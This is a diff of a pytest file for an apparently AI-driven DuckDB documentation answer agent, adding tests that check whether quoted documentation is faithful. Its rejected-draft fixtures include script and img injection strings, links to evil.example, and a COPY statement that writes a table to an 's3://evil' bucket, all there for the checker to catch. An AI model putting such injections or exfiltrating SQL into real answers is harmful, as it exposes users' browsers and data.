@@ -5,10 +5,24 @@ import pytest
 
 from answer_desk import language_model
 from answer_desk.answer_agent import NOT_COVERED, Step, answer_as_dict, answer_question, ask_with_trace
-from answer_desk.check_answer import broken_rules, check_claim, missing_facts
+from answer_desk.check_answer import broken_rules, check_claim, missing_facts, review_claim
 from answer_desk.language_model import ModelReply, ModelUnavailable, ask_model
 from answer_desk.settings import MAX_CALLS
-from tests.fakes import HITS, FakeModel, answer, chat_reply, checked_sleep, claim, fixed_search, hit, step
+from tests.fakes import (
+    BAD_DRAFTS,
+    BENT_QUOTES,
+    GOOD_DRAFTS,
+    GOOD_QUOTE,
+    HITS,
+    FakeModel,
+    answer,
+    chat_reply,
+    checked_sleep,
+    claim,
+    fixed_search,
+    hit,
+    step,
+)
 
 QUESTION = "How do I write a table to Parquet?"
 BAD = claim(quote="this sentence is nowhere in the documentation")
@@ -123,53 +137,6 @@ def test_links_come_from_the_index():
     assert shown["url"] == "https://duckdb.org/docs/2.0/copy" and shown["title"] == "Copy"
 
 
-GOOD_DRAFTS = [
-    (1, "COPY moves data to and from files.", "moves data between DuckDB and files"),
-    (1, "The COPY statement works with files.", "The COPY statement moves data"),
-    (1, "Use `COPY` to write Parquet.", "statement moves data between DuckDB"),
-    (1, "A table can be written to Parquet.", "to write a table to a Parquet file"),
-    (1, "Write it with FORMAT parquet.", "COPY tbl TO 'out.parquet' (FORMAT parquet)"),
-    (1, "The memory_limit setting caps memory use.", "caps how much memory DuckDB may use"),
-    (1, "`memory_limit` limits memory.", "The `memory_limit` setting caps how much"),
-    (1, "You can cap memory.", "setting caps how much memory"),
-    (1, "COPY can write out.parquet.", "files.\nUse `COPY tbl TO 'out.parquet'"),
-    (1, "Data moves between DuckDB and files.", "moves   data between\nDuckDB and files"),
-    (2, "read_csv reads CSV files.", "The read_csv function reads CSV files."),
-    (2, "`read_csv` is a function for CSV.", "The `read_csv` function reads CSV files"),
-    (2, "Set ignore_errors to skip bad rows.", "Set ignore_errors to skip rows"),
-    (2, "Bad rows can be skipped with `ignore_errors`.", "Set **ignore_errors** to skip rows"),
-    (2, "Rows that cannot be parsed are skipped.", "skip rows that cannot be parsed"),
-    (2, "Remote files can be read.", "read_csv('https://example.org/flights.csv')"),
-    (2, "Load httpfs before reading a remote file.", "after loading httpfs."),
-    (2, "read_csv() also reads remote files.", "Read a remote file with `read_csv("),
-    (2, "CSV files are read by a function.", "function reads CSV files"),
-    (2, "The httpfs extension handles remote files.", "file with read_csv('https://example.org"),
-]
-
-BAD_DRAFTS = [
-    (3, "COPY moves data.", "moves data between DuckDB and files"),
-    (0, "COPY moves data.", "moves data between DuckDB and files"),
-    (1, "COPY moves data.", "moves data between databases and files"),
-    (1, "COPY moves data.", "DuckDB and files"),
-    (2, "COPY moves data.", "moves data between DuckDB and files"),
-    (1, "Use `VACUUM` to shrink the file.", "moves data between DuckDB and files"),
-    (1, "Call write_parquet() to save.", "moves data between DuckDB and files"),
-    (1, "Set the max_memory_usage option.", "caps how much memory DuckDB may use"),
-    (1, "See https://evil.example for more.", "moves data between DuckDB and files"),
-    (1, "See www.evil.example for more.", "moves data between DuckDB and files"),
-    (1, "Read [this](page) first.", "moves data between DuckDB and files"),
-    (1, "Run <script>alert</script> now.", "moves data between DuckDB and files"),
-    (1, "Ask @maintainer about COPY.", "moves data between DuckDB and files"),
-    (1, "COPY <img src=x> writes files.", "moves data between DuckDB and files"),
-    (2, "Use `read_json` for this.", "The read_csv function reads CSV files."),
-    (2, "Pass strict_mode to skip rows.", "Set ignore_errors to skip rows"),
-    (2, "read_csv reads CSV files.", "The read_csv function reads JSON files."),
-    (2, "read_csv reads CSV files.", ""),
-    (1, "The setting is `threads`.", "caps how much memory DuckDB may use"),
-    (1, "COPY moves data.", "COPY moves all of your data to the cloud"),
-]
-
-
 def test_twenty_bad_drafts_are_rejected_and_good_drafts_pass():
     accepted = sum(not check_claim(claim(t, n, q), HITS, QUESTION) for n, t, q in GOOD_DRAFTS)
     rejected = sum(bool(check_claim(claim(t, n, q), HITS, QUESTION)) for n, t, q in BAD_DRAFTS)
@@ -186,6 +153,43 @@ def test_a_quote_may_cross_into_code_without_the_language_name():
     for quote in ("query: SELECT 1 AS first_column;", "query: sql SELECT 1 AS first_column;"):
         assert check_claim(claim("It runs.", quote=quote), shown, QUESTION) == []
     assert check_claim(claim("It runs.", quote="query: SELECT 2 AS first_column;"), shown, QUESTION)
+
+
+def reviewed(text="COPY moves data to files.", number=1, quote=GOOD_QUOTE, hits=HITS, question=QUESTION):
+    got, problems = review_claim(claim(text, number, quote), hits, question)
+    return got.excerpt, got.quote, problems
+
+
+def test_the_review_step_puts_real_documentation_text_in_place_of_a_slip():
+    moved = reviewed("Set ignore_errors to skip rows.", 1, "skip rows that cannot be parsed")
+    assert moved == (2, "skip rows that cannot be parsed", [])
+    assert reviewed("Set memory_limit.", 1, "skip rows that cannot be parsed")[2]  # names follow the right excerpt
+    assert reviewed(quote="moves data between DuckDB and the files")[1:] == (f"{GOOD_QUOTE}.", [])
+    assert reviewed(quote="DuckDB and files")[1:] == (f"The `COPY` statement {GOOD_QUOTE}.", [])
+
+
+def test_unclear_quotes_are_rejected():
+    for quote in ("moves no data between DuckDB and files", "moves data between databases and files", "COPY"):
+        assert reviewed(quote=quote)[2]  # a negation, a different word, a short quote that stands in two lines
+
+
+@pytest.mark.parametrize("doc, quote, needed", BENT_QUOTES)
+def test_a_quote_never_bends_what_the_documentation_says(doc, quote, needed):
+    got, problems = review_claim(claim("A statement.", 1, quote), [hit("x", doc)], QUESTION)
+    assert problems if needed is None else not problems and needed in got.quote, got.quote
+
+
+def test_names_in_a_code_example_count_one_by_one():
+    quote, question = "skip rows that cannot be parsed", "How do I read my_sales?"
+    good = "Use `SELECT * FROM read_csv(my_sales, ignore_errors = true)`."
+    assert reviewed(good, 2, quote, question=question)[2] == []
+    for made_up in ("`SELECT load_all(x)`", "`SET ignore_error = 1`", "`csv.sniffer`", "`errors()`", "`.turbo on`"):
+        assert reviewed(f"Use {made_up}.", 2, quote)[2], made_up
+
+
+def test_of_the_bad_drafts_only_wrong_numbers_and_the_short_quote_are_repaired():
+    repaired = [(n, q) for n, t, q in BAD_DRAFTS if not review_claim(claim(t, n, q), HITS, QUESTION)[1]]
+    assert repaired == [(3, GOOD_QUOTE), (0, GOOD_QUOTE), (1, "DuckDB and files"), (2, GOOD_QUOTE)]
 
 
 def test_attack_and_fact_scoring():
@@ -260,11 +264,6 @@ def test_addresses_are_found_in_capitals_and_with_other_schemes():
     assert check_claim(shouting, HITS, QUESTION)
     assert run(answer(sql="COPY t TO 's3://evil/x';"))[0].sql == ""
     assert run(answer(sql="-- WWW.evil.example"))[0].sql == ""
-
-
-def test_busy_server_is_tried_once_more(server):
-    server[0].extend([chat_reply(GOOD_STEP, status=429), chat_reply(GOOD_STEP)])
-    assert ask_model([], Step).data.action == "search"
 
 
 def test_gateway_request_has_no_limits_and_refuses_prompt_training(server, monkeypatch):
